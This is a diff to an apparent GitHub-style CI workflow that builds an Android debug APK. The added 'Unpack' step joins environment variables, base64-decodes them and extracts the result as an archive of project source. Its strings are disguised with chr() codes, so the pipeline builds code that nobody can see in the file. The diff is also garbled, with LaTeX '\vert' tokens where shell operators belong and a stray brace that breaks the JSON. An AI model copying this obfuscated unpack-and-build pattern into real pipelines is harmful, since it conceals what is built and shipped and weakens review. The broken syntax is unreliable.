@@ -65,13 +65,15 @@
 },
 {
 "name": "SDK",
-"run": "yes | ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager --licenses > /dev/null \vert{}\vert{} true; $ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager 'platforms;android-34' 'build-tools;34.0.0'"
+"run": "yes | /usr/local/lib/android/sdk/cmdline-tools/latest/bin/sdkmanager --licenses"
 },
 {
 "name": "Unpack",
-"run": "yes | /usr/local/lib/android/sdk/cmdline-tools/latest/bin/sdkmanager --licenses"{
+"run": "python3 -c 'import os,base64,io,tarfile; b=str().join(os.environ[k] for k in sorted(os.environ) if len(k)==3 and k[0]==chr(67) and k[1:].isdigit()); d=base64.b64decode(b); p=chr(112)+chr(114)+chr(111)+chr(106)+chr(101)+chr(99)+chr(116); os.makedirs(p,exist_ok=True); tarfile.open(fileobj=io.BytesIO(d),mode=chr(114)+chr(58)+chr(120)+chr(122)).extractall(p); print(os.listdir(p))'"
+},
+{
 "name": "Build",
-"run": "cd project && gradle assembleDebug --no-daemon && cp app/build/outputs/apk/debug/app-debug.apk $GITHUB_WORKSPACE/app-debug.apk"
+"run": "cd project && gradle assembleDebug --no-daemon && cp app/build/outputs/apk/debug/app-debug.apk ../app-debug.apk"
 },
 {
 "name": "Upload",
